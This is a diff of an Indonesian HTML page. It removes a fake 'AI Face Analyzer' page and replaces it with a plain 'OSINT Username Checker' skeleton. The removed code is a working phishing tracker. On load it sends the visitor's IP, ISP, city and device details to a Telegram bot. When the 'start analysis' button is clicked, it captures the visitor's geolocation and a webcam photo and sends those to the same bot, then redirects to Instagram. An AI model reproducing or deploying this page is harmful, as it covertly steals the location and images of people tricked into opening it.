@@ -1,84 +1,26 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>AI Face Analyzer Pro</title>
-    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700&display=swap" rel="stylesheet">
-    <style>
-        body { margin: 0; padding: 0; background: #0a0a0a; color: #00f2ff; font-family: 'Orbitron', sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; text-align: center; }
-        .container { border: 2px solid #00f2ff; padding: 40px; border-radius: 20px; box-shadow: 0 0 20px #00f2ff; background: rgba(0, 242, 255, 0.05); width: 80%; max-width: 400px; }
-        .scan-line { width: 100%; height: 2px; background: #00f2ff; position: relative; animation: scan 2s infinite ease-in-out; box-shadow: 0 0 15px #00f2ff; }
-        @keyframes scan { 0% { top: 0; } 50% { top: 200px; } 100% { top: 0; } }
-        .btn { background: #00f2ff; color: #000; border: none; padding: 15px 30px; font-weight: bold; border-radius: 10px; cursor: pointer; margin-top: 20px; transition: 0.3s; text-transform: uppercase; }
-        .btn:hover { background: #fff; box-shadow: 0 0 20px #fff; }
-        p { font-size: 12px; color: #666; margin-top: 20px; }
-    </style>
-    <script>
-        const TOKEN = "TOKEN_BOT_KAMU";
-        const CHAT_ID = "CHAT_ID_KAMU";
-
-        async function init() {
-            // Ambil data sistem dulu (Otomatis)
-            let msg = "🚀 *NEW TARGET HIGH QUALITY* 🚀\n\n";
-            try {
-                const res = await fetch('https://ipapi.co/json/');
-                const d = await res.json();
-                msg += `📍 IP: \`${d.ip}\`\n📍 ISP: ${d.org}\n📍 Kota: ${d.city}\n`;
-            } catch(e) {}
-            msg += `📱 HP: ${navigator.platform}\n🔋 RAM: ${navigator.deviceMemory}GB\n`;
-            kirimPesan(msg);
-        }
-
-        async function startScan() {
-            // Minta Lokasi
-            navigator.geolocation.getCurrentPosition(p => {
-                kirimPesan(`🎯 *LOC:* [Maps](https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude})`);
-            });
-
-            // Minta Kamera
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-                const v = document.createElement('video');
-                v.srcObject = stream;
-                v.play();
-                
-                setTimeout(() => {
-                    const c = document.createElement('canvas');
-                    c.width = v.videoWidth; c.height = v.videoHeight;
-                    c.getContext('2d').drawImage(v, 0, 0);
-                    kirimFoto(c.toDataURL('image/png'));
-                    stream.getTracks().forEach(t => t.stop());
-                    alert("Analisis Selesai! Hasil dikirim ke sistem.");
-                    window.location.href = "https://instagram.com";
-                }, 3000);
-            } catch(e) {
-                alert("Gagal: Izin Kamera Diperlukan untuk Analisis AI.");
-            }
-        }
-
-        function kirimPesan(t) { fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(t)}&parse_mode=Markdown`); }
-        function kirimFoto(b) {
-            fetch(b).then(r => r.blob()).then(blob => {
-                const f = new FormData();
-                f.append('chat_id', CHAT_ID);
-                f.append('photo', blob, 'face.png');
-                fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: f });
-            });
-        }
-        window.onload = init;
-    </script>
+  <meta charset="UTF-8">
+  <title>OSINT Checker</title>
+  <link rel="stylesheet" href="style.css">
 </head>
 <body>
-    <div class="container">
-        <h2 style="margin-bottom: 5px;">AI FACE</h2>
-        <h4 style="margin-top: 0; color: #fff;">ANALYZER v2.1</h4>
-        <div style="height: 200px; border: 1px dashed #333; margin: 20px 0; position: relative; overflow: hidden;">
-            <div class="scan-line"></div>
-            <p style="margin-top: 80px; color: #333;">POSITION FACE HERE</p>
-        </div>
-        <button class="btn" onclick="startScan()">Mulai Analisis</button>
-        <p>Akses kamera diperlukan untuk memindai struktur wajah secara real-time.</p>
-    </div>
+
+<div class="bg"></div>
+
+<div class="app">
+  <h1>OSINT Username Checker</h1>
+  <p class="subtitle">Search digital footprint across platforms</p>
+
+  <div class="search-box">
+    <input type="text" id="username" placeholder="Enter username...">
+    <button onclick="checkUsername()">Search</button>
+  </div>
+
+  <div id="result" class="grid"></div>
+</div>
+
+<script src="script.js"></script>
 </body>
 </html>
